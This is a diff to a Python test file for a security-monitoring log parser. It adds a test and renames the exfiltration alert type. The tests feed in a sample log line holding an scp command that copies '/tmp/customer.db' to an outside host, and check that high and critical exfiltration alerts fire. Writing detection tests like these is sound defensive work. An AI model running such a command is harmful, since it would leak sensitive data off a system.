@@ -2087,6 +2087,29 @@ class BackendHardeningTests(unittest.TestCase):
         self.assertEqual(incidents[0]["ip"], "192.168.56.102")
         self.assertEqual(incidents[0]["user"], "socuser")
 
+    def test_scp_command_emits_data_exfiltration_attempt(self):
+        self.reset_runtime_state()
+        event = parse_line(
+            "2026-04-26T18:24:00.498504+01:00 host bash[4006]: "
+            "socuser: COMMAND=scp /tmp/customer.db backup@203.0.113.10:/drop/"
+        )
+        self.assertIsNotNone(event)
+
+        add_event(event)
+        alerts_by_type = {alert["type"]: alert for alert in process_event(event)}
+
+        self.assertIn("DATA_EXFILTRATION_ATTEMPT", alerts_by_type)
+        self.assertEqual(alerts_by_type["DATA_EXFILTRATION_ATTEMPT"]["severity"], "HIGH")
+        self.assertEqual(
+            alerts_by_type["DATA_EXFILTRATION_ATTEMPT"]["command"],
+            "scp /tmp/customer.db backup@203.0.113.10:/drop/",
+        )
+        self.assertEqual(
+            alerts_by_type["DATA_EXFILTRATION_ATTEMPT"]["remote_target"],
+            "backup@203.0.113.10:/drop/",
+        )
+        self.assertEqual(alerts_by_type["DATA_EXFILTRATION_ATTEMPT"]["tool"], "scp")
+
     def test_compromise_followed_by_scp_emits_confirmed_data_exfiltration(self):
         self.reset_runtime_state()
         emitted_alerts = []
@@ -2111,12 +2134,18 @@ class BackendHardeningTests(unittest.TestCase):
         alerts_by_type = {alert["type"]: alert for alert in emitted_alerts}
 
         self.assertIn("HOST_COMPROMISE_CRITICAL", alerts_by_type)
-        self.assertIn("DATA_EXFILTRATION", alerts_by_type)
+        self.assertIn("DATA_EXFILTRATION_ATTEMPT", alerts_by_type)
         self.assertIn("DATA_EXFILTRATION_CONFIRMED", alerts_by_type)
-        self.assertEqual(alerts_by_type["DATA_EXFILTRATION"]["severity"], "HIGH")
-        self.assertEqual(alerts_by_type["DATA_EXFILTRATION"]["command"], "scp /tmp/customer.db backup@203.0.113.10:/drop/")
-        self.assertEqual(alerts_by_type["DATA_EXFILTRATION"]["remote_target"], "backup@203.0.113.10:/drop/")
-        self.assertEqual(alerts_by_type["DATA_EXFILTRATION"]["tool"], "scp")
+        self.assertEqual(alerts_by_type["DATA_EXFILTRATION_ATTEMPT"]["severity"], "HIGH")
+        self.assertEqual(
+            alerts_by_type["DATA_EXFILTRATION_ATTEMPT"]["command"],
+            "scp /tmp/customer.db backup@203.0.113.10:/drop/",
+        )
+        self.assertEqual(
+            alerts_by_type["DATA_EXFILTRATION_ATTEMPT"]["remote_target"],
+            "backup@203.0.113.10:/drop/",
+        )
+        self.assertEqual(alerts_by_type["DATA_EXFILTRATION_ATTEMPT"]["tool"], "scp")
         self.assertEqual(alerts_by_type["DATA_EXFILTRATION_CONFIRMED"]["severity"], "CRITICAL")
         self.assertEqual(alerts_by_type["DATA_EXFILTRATION_CONFIRMED"]["command"], "scp /tmp/customer.db backup@203.0.113.10:/drop/")
         self.assertEqual(alerts_by_type["DATA_EXFILTRATION_CONFIRMED"]["remote_target"], "backup@203.0.113.10:/drop/")
@@ -3612,7 +3641,7 @@ class BackendHardeningTests(unittest.TestCase):
             alerts_by_type.setdefault(entry["alert"]["type"], entry)
 
         expected_types = {
-            "DATA_EXFILTRATION",
+            "DATA_EXFILTRATION_ATTEMPT",
             "INVALID_USER_SPRAY",
             "LATERAL_MOVEMENT_SSH",
             "PORT_SCAN",
